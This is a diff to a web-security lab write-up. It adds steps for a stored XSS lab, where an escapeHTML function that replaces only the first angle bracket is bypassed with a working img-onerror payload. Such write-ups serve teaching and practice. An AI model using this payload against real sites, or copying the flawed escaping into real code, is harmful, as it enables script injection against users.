@@ -460,8 +460,19 @@ viewed.***
 - Solution
 
     1. Post a normal comment.
-    2. Inspect the request made
-    3. `:set filetype=javascript`
+    2. *`⌘ + ⌥ + I`* To open Inspector and press the *Reload* button under the *Network* tab for detailed info.
+    3. Notice an endpoint `/loadCommentsWithVulnerableEscapeHtml.js`
+        ```js
+        function escapeHTML(html) {
+            return html.replace('<', '&lt;').replace('>', '&gt;');
+        }
+        ```
+    4. It might look because it attempts to encode angle brackets but it's not, because *["only the first occurrence will be replaced"](https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Global_Objects/String/replace)*.
+    5. After trying `<h1><h1><h1/><h1/>` and observing that it works, an XSS can be crafted.
+    6. XSS
+        ```html
+        <h1><img src="0" onerror="alert(document.domain)">meow</img></h1>
+        ```
 
 </details>
 
